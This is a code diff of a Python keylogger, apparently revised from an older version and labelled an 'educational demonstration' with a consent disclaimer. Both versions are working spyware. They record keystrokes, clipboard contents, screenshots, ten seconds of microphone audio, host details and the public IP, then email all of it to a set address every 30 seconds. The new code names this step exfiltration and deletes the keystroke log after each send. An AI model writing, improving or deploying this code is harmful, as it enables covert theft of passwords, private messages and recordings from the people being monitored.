@@ -1,189 +1,209 @@
-#!/usr//bin/python3
+#!/usr/bin/python3
+"""Educational keylogger demonstration.
 
+IMPORTANT: This program records keystrokes and other sensitive data, including
+audio, screenshots, clipboard contents, system information, and IP addresses.
+Use it only on a device you own or are explicitly authorized to monitor, with
+the informed consent of every user who may be affected, and in compliance with
+all applicable laws and policies. Never use this program for covert monitoring,
+unauthorized access, or misuse of personal data.
+"""
+
+import base64
+import os
 try:
-    from email.message import EmailMessage
-    import imghdr
-    import smtplib
-    from  threading import Thread ,Timer
-    import socket
-    import platform
-    import os
-    import time
+    import socket 
+    import platform 
+    import mimetypes 
+    from datetime import datetime 
+    from threading import Thread,Timer
+    from pynput import keyboard
     import pyperclip as pc
-    from pynput.keyboard import Key,Listener
-    from scipy.io.wavfile import write
     import sounddevice as sd
-    from requests import get
+    from scipy.io.wavfile import write
     from PIL import ImageGrab
-
+    import mailtrap as mt
+    from dotenv import load_dotenv 
 
 except ModuleNotFoundError:
     from subprocess import call
-    modules = ["pyperclip","sounddevice","pynput","imghdr","scipy"]
-    call("pip install " + ' '.join(modules), shell=True)
+    modules = ["pyperclip","sounddevice","pynput","scipy","requests","Pillow","dotenv","mailtrap"]
+    call("pip3 install " + ' '.join(modules), shell=True)
+
+    import socket 
+    import platform 
+    import mimetypes 
+    from datetime import datetime 
+    from threading import Thread,Timer
+    from pynput import keyboard
+    import pyperclip as pc
+    import sounddevice as sd
+    from scipy.io.wavfile import write
+    from PIL import ImageGrab
+    import mailtrap as mt
+    from dotenv import load_dotenv 
+
+# --- CONFIGURATION & ENVIRONMENT --- 
+load_dotenv()
+SENDEREMAIL = os.getenv("SENDEREMAIL")
+TOKEN = os.getenv("TOKEN")
+RECEIVEREMAIL = os.getenv("RECEIVEREMAIL")
+if not all([SENDEREMAIL, TOKEN, RECEIVEREMAIL]):
+    raise RuntimeError("Missing critical environment variables.")
+FILEPATH = os.path.join(os.path.dirname(os.path.abspath(__file__)), "")
+LOGKEYS = "keylog.txt"
+LOGSYSTEM = "systeminfo.txt"
+LOGCLIPBOARD = "clipboard.txt"
+LOGAUDIO = "audio.wav"
+LOGIMAGE = "image.png"
+REPORTINTERVAL = 30 # seconds
+MICDURATION = 10 # seconds
+
+# --- CORE FUNCTIONS ---
+
+"""Captures device information."""
+def getsysteminfo(): 
+    try:
+        hostname = socket.gethostname()
+        ipaddr = socket.gethostbyname(hostname)
+        public_ip=os.popen("curl -s 'http://checkip.dyndns.org' | sed 's/.*Current IP Address: \\([0-9\\.]*\\).*/\\1/g'").read().strip()
+        with open(os.path.join(FILEPATH, LOGSYSTEM), "w") as f:
+            f.write(f"PublicIp: {public_ip}\n")
+            f.write(f"Timestamp: {datetime.now()}\n")
+            f.write(f"Hostname: {hostname}\n")
+            f.write(f"Local IP: {ipaddr}\n")
+            f.write(f"System: {platform.system()} {platform.release()}\n")
+            f.write(f"Machine: {platform.machine()}\n")
+            f.write(f"Processor: {platform.processor()}\n")
+    except Exception as e:
+        print(f"System collection error: {e}")
 
 
-finally:
-    keys_information="key_log.txt"
-    system_information="systeminfo.txt"
-    clipboard_information="clipboard.txt"
-    audio_information="audio.wav"
-    screenshot_information="image.png"
+"""Captures user audio."""
+def recordaudio(): 
+    fs = 44100
+    try:
+        recording = sd.rec(int(MICDURATION * fs), samplerate=fs, channels=2, blocking=True)
+        sd.wait() 
+        write(os.path.join(FILEPATH, LOGAUDIO), fs, recording)
+    except Exception as e:
+        print(f"Audio error: {e}")
 
-    microphone_time=10
 
-    email_address=" "
-    password=" "
-    toaddr=" "
-    file_path=os.path.dirname(os.path.abspath(__file__))+'/'
-    time_to_send_report=30
+"""Captures screenshot."""
+def takescreenshot():
+    try:
+        img = ImageGrab.grab()
+        img.save(os.path.join(FILEPATH, LOGIMAGE))
+    except Exception as e:
+        print(f"Screenshot error: {e}")
 
-    def send_mail(toaddr):
-        
-        fromaddr=email_address
-        msg=EmailMessage()
 
-        msg['From']=fromaddr
-        msg['To']=toaddr
-        msg['Subject']="Log File"
-        msg.set_content("Log Data")
-        files=["key_log.txt","systeminfo.txt","clipboard.txt"]
-        for file in files:
-            with open(file,'rb')as f:
-                file_data=f.read()
-                file_name=f.name
-            msg.add_attachment(file_data,maintype="application", subtype="octet-stream", filename=file_name)
-        
-        with open("image.png","rb") as f:
-            file_data=f.read()
-            file_type=imghdr.what(f.name)
-            filename=f.name
-        msg.add_attachment(file_data,maintype="image",subtype=file_type,filename=filename)
-        
-        with open("audio.wav","rb") as f:
-            file_data=f.read()
-            file_name=f.name
-        msg.add_attachment(file_data,maintype="audio",subtype="octet-stream",filename=file_name)
+"""Captures clipboard data."""
+def logclipboard(): 
+    try:
+        data = pc.paste()
+        with open(os.path.join(FILEPATH, LOGCLIPBOARD), "a") as f:
+            f.write(f"[{datetime.now()}] {data}\n")
+    except Exception as e:
+        print(f"Clipboard error: {e}")
 
+
+"""Captures keystrokes."""
+def logkey(keystr):
+    try:
+        with open(os.path.join(FILEPATH, LOGKEYS), "a") as f:
+            f.write(keystr)
+    except Exception as e:
+        print(f"Keylog error: {e}")
+
+"""Exfiltrates the gathered data via email."""
+def sendreport(): 
+    filestosend=[
+        os.path.join(FILEPATH, LOGKEYS),
+        os.path.join(FILEPATH, LOGSYSTEM),
+        os.path.join(FILEPATH, LOGCLIPBOARD),
+        os.path.join(FILEPATH, LOGAUDIO),
+        os.path.join(FILEPATH, LOGIMAGE),
+        ]
+    attachments = []
+    for file in filestosend:
+        if not os.path.exists(file):
+            print(f"skipping missing file: {file}")
+            continue
         try:
-            s=smtplib.SMTP('smtp-mail.outlook.com',587)
-            s.starttls()
-            s.login(fromaddr,password)
-            text=msg.as_string()
-            s.sendmail(fromaddr,toaddr,text)
-            print("Mail was sent sucessfully")
-        except smtplib.SMTPException:
-            print("Mail was not sent sucessfully")
-        s.quit()
-
-    def computer_information():
-        with open(file_path+system_information,"a") as f:
-            hostname=socket.gethostname()
-            IPAddr=socket.gethostbyname(hostname)
-            try:
-                public_ip=get('https://api.ipify.org').text
-                f.write("Public IP Address: "+public_ip+"\n")
-            except Exception:
-                f.write("couldnt get public Ip Address")
-            f.write("Processor: "+ platform.processor()+'\n')
-            f.write("System: "+platform.system()+" "+platform.version()+"\n")
-            f.write("Machine: "+platform.machine()+"\n")
-            f.write("HostName: "+hostname+"\n")
-            f.write("Private IP Address: "+IPAddr+"\n")
-    computer_information()
-
-
-    def copy_clipboard():
-        with open(file_path+clipboard_information,"a") as f:
-            try:
-                clip_data=pc.paste()
-                f.write("Clipboard Data:\n"+clip_data)
-            except:
-                f.write("Clipboard Error")
-
-
-    def microphone():
-        freq=44100
-        seconds=microphone_time
-        audiorecording=sd.rec(int(seconds*freq),samplerate=freq,channels=2,blocking=True)
-        sd.wait()
-        write(file_path+audio_information,freq,audiorecording)
-
-
-    def screenshot():
-        im=ImageGrab.grab()
-        im.save(file_path+screenshot_information)
-
-
-    def report():  
-        # This code runs every <time_to_send_report> time
-        screenshot()
-        copy_clipboard()
-        send_mail(toaddr)
-        timer = Timer(time_to_send_report, function=report)
-        timer.daemon=True
-        timer.start()
+            with open(file, "rb") as f:
+                data = f.read()
+                mimetype, _ = mimetypes.guess_type(file)
+                attachments.append(mt.Attachment(
+                    content=base64.b64encode(data),
+                    filename=os.path.basename(file),
+                    mimetype=mimetype or "application/octet-stream",
+                ))
+        except Exception as e:
+            print(f"Attachment error {file}: {e}")
+    sent_ok = False
+    try:
+        mail = mt.Mail(
+                sender=mt.Address(email=SENDEREMAIL, name="Mailtrap Test"),
+                to=[mt.Address(email=RECEIVEREMAIL)],
+                subject="Report",
+                text="Attached are the latest logs and captures.",
+                attachments=attachments,            )
+        client = mt.MailtrapClient(token=TOKEN)
+        response = client.send(mail)
+        sent_ok = True 
+        print(response)
+    except Exception as e:
+        print(f"Mail transmission error: {e}")
     
-
-    count=0
-    keys=[]
-
-    def on_press(key):
-        global keys,count
-        
-        print(key)
-        keys.append(key)
-        count+=1
-        if count>=1:
-            count=0
-            write_file(keys)
-            keys=[]
+    # Fresh keylog after every successful send: no repetition.
+    if sent_ok:
+        try:
+            keylogpath = os.path.join(FILEPATH, LOGKEYS)
+            if os.path.exists(keylogpath):
+                os.remove(keylogpath)
+        except Exception as e:
+            print(f"Keylog reset error: {e}")
 
 
-    def write_file(keys):
-        with open(file_path+keys_information,"a") as f:
-            for key in keys:
-                k=str(key).replace("'","")
-                if k.find("space")>0:
-                    f.write(" ")
-                    f.close()
-                elif k.find("enter")>0:
-                    f.write("[Enter]\n")
-                    f.close()
-                elif k.find('decimal')>0:
-                    f,write('.')
-                elif k.find("ctrl")>0:
-                    f.write('[CTRL]')
-                    f.close()
-                elif k.find("key")==-1:
-                    f.write(k)
-                    f.close()
+"""The eternal cycle of collection."""
+def reportloop():
+    takescreenshot()
+    logclipboard()
+    sendreport()
+    # Schedule next report
+    t = Timer(REPORTINTERVAL, reportloop)
+    t.daemon = True
+    t.start()
 
+# --- INTERFACE HANDLERS ---
+def onpress(key):
+    try:
+        if key == keyboard.Key.space:
+             k = " "
+        elif key == keyboard.Key.enter:
+             k = "[ENTER]\n"
+        elif hasattr(key, "char") and key.char:
+             k = key.char
+        else:
+             k = f"[{key.name.upper()}]"
+        logkey(k)
+    except Exception as e:
+        print(f"Keypress processing error: {e}")
 
-    def on_release(key):
-        if key == Key.esc:
-            sd.stop()
-            return False
-    
-
-    current_time=time.time()
-    end_time=time.time()+3
-        
-        
-    while(current_time<end_time):
-        with Listener(on_press=on_press,on_release=on_release) as listener :
+def surveillance():
+    getsysteminfo()
+    # Start the repeating report thread
+    reportthread = Thread(target=reportloop, daemon=True)
+    reportthread.start()
+    # Start the audio recording thread (runs once in your original logic)
+    audiothread = Thread(target=recordaudio, daemon=True)
+    audiothread.start()
+    try:
+        with keyboard.Listener(on_press=onpress) as listener:
             listener.join()
-        thread1=Thread(target=microphone)
-        thread1.start()
-        thread1.join()
-        report()
-
-    #time for deletion
-    time.sleep(120)
-
-    # Delete files 
-    delete_files = [system_information, audio_information, clipboard_information, screenshot_information, keys_information]
-    for file in delete_files:
-        os.remove(file_path +file)
-
-    
+    except KeyboardInterrupt:
+        print("Terminating...")
+if __name__ == "__main__":
+    surveillance() 
